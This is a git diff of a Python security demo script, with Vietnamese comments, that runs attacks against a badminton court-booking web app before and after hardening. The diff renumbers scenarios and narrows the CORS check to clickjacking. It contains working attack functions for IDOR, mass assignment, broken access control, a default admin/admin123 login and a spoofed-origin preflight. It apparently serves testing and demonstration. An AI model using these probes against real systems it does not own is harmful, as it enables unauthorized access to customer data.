@@ -8,7 +8,7 @@ Chạy cùng một kịch bản tấn công lên hai hệ thống rồi in bản
 
 Chạy trên VPS (để có "IP khác" cho lỗ hổng #2 bằng cách gọi thẳng backend trong mạng Docker):
     python3 deploy/attack_demo.py --env-file deploy/.env
-    python3 deploy/attack_demo.py --env-file deploy/.env --only 5,6,7      # chỉ demo vài lỗ hổng
+    python3 deploy/attack_demo.py --env-file deploy/.env --only 4,5,6      # chỉ demo vài lỗ hổng
 
 Biến trong --env-file (hoặc biến môi trường):
     STAFF_ADMIN_PASSWORD                         mật khẩu ADMIN production (để xác thực email khách test)
@@ -174,7 +174,7 @@ def v3_token_after_logout(t: Target) -> Outcome:
     return Outcome(ok(st), f"đã logout, dùng lại access token cũ -> {st}")
 
 
-def v5_idor(t: Target) -> Outcome:
+def v4_idor(t: Target) -> Outcome:
     a, b = customers(t)
     booking = book_any_court(t, a["token"])
     if not booking:
@@ -184,7 +184,7 @@ def v5_idor(t: Target) -> Outcome:
     return Outcome(ok(st) or ok(st2), f"B xem đơn của A -> {st}; B hủy đơn của A -> {st2} {(data(body2) or {}).get('status', '')}")
 
 
-def v6_mass_assignment(t: Target) -> Outcome:
+def v5_mass_assignment(t: Target) -> Outcome:
     a, b = customers(t)
     booking = book_any_court(t, b["token"], {"khachhangId": a["khachhangId"]})
     if not booking:
@@ -194,7 +194,7 @@ def v6_mass_assignment(t: Target) -> Outcome:
     return Outcome(in_a, f"B gửi khachhangId của A -> đơn {booking['lichdatCode']} {'nằm trong danh sách của A' if in_a else 'vẫn thuộc về B'}")
 
 
-def v7_broken_access_control(t: Target) -> Outcome:
+def v6_broken_access_control(t: Target) -> Outcome:
     _, c = customers(t)
     st, body, _ = t.api.call("GET", "/api/v1/khachhangs", token=c["token"])
     leaked = len(data(body) or []) if ok(st) else 0
@@ -202,31 +202,34 @@ def v7_broken_access_control(t: Target) -> Outcome:
     return Outcome(ok(st) or ok(st2), f"token khách: danh sách khách hàng -> {st} ({leaked} bản ghi, có SĐT/email); báo cáo doanh thu -> {st2}")
 
 
-def v8_default_credentials(t: Target) -> Outcome:
+def v7_default_credentials(t: Target) -> Outcome:
     st, _ = login(t, "/api/v1/auth/login", {"username": "admin", "password": "admin123"})
     return Outcome(st == 200, f"đăng nhập admin / admin123 -> {st}")
 
 
-def v9_cors_and_headers(t: Target) -> Outcome:
+def v8_clickjacking(t: Target) -> Outcome:
+    # Chỉ chấm điểm phần chống nhúng iframe (clickjacking). Preflight CORS từ origin lạ được ghi lại để tham khảo nhưng
+    # không tính: ở stack demo, Cloudflare Access chặn preflight (403 trang lỗi của Cloudflare) trước khi tới backend, và
+    # API dùng Bearer token trong header + allowCredentials=false nên CORS "*" không đọc được dữ liệu của nạn nhân.
     evil = "https://evil.example.com"
     st, _, h = t.api.call("OPTIONS", "/api/v1/customer/bookings", headers={"Origin": evil, "Access-Control-Request-Method": "GET",
                                                                           "Access-Control-Request-Headers": "authorization"})
     acao = h.get("access-control-allow-origin")
     _, _, fh = t.fe.call("GET", "/")
     frame_protected = "frame-ancestors" in (fh.get("content-security-policy") or "") or bool(fh.get("x-frame-options"))
-    exploited = acao in (evil, "*") or not frame_protected
-    return Outcome(exploited, f"CORS từ {evil}: {st} ACAO={acao}; FE chống nhúng iframe: {'có' if frame_protected else 'KHÔNG'}")
+    return Outcome(not frame_protected,
+                   f"FE chống nhúng iframe: {'có' if frame_protected else 'KHÔNG'} (tham khảo: preflight CORS từ {evil} -> {st}, ACAO={acao})")
 
 
 SCENARIOS = {
     1: ("Brute-force mật khẩu đăng nhập (A07)", v1_brute_force),
     2: ("Lạm dụng khóa tài khoản để DoS chủ tài khoản (A07)", v2_lockout_dos),
     3: ("Access token còn dùng được sau khi đăng xuất (A07)", v3_token_after_logout),
-    5: ("IDOR: xem / hủy đơn của khách khác (A01)", v5_idor),
-    6: ("Mass assignment: đặt sân dưới tên người khác (A01/A08)", v6_mass_assignment),
-    7: ("Token khách gọi API của nhân viên (A01)", v7_broken_access_control),
-    8: ("Mật khẩu mặc định admin/admin123 (A07)", v8_default_credentials),
-    9: ("CORS mọi origin + thiếu header chống clickjacking (A05)", v9_cors_and_headers),
+    4: ("IDOR: xem / hủy đơn của khách khác (A01)", v4_idor),
+    5: ("Mass assignment: đặt sân dưới tên người khác (A01/A08)", v5_mass_assignment),
+    6: ("Token khách gọi API của nhân viên (A01)", v6_broken_access_control),
+    7: ("Mật khẩu mặc định admin/admin123 (A07)", v7_default_credentials),
+    8: ("Thiếu header chống clickjacking (A05)", v8_clickjacking),
 }
 
 
@@ -249,7 +252,7 @@ def main() -> int:
     parser.add_argument("--after-api", default="https://api-badminton.quangvinh.me")
     parser.add_argument("--after-fe", default="https://badminton.quangvinh.me")
     parser.add_argument("--env-file", default=None)
-    parser.add_argument("--only", default="", help="vd: 1,5,9")
+    parser.add_argument("--only", default="", help="vd: 1,4,8")
     parser.add_argument("--out-dir", default=str(Path(__file__).parent / "reports"))
     args = parser.parse_args()
 
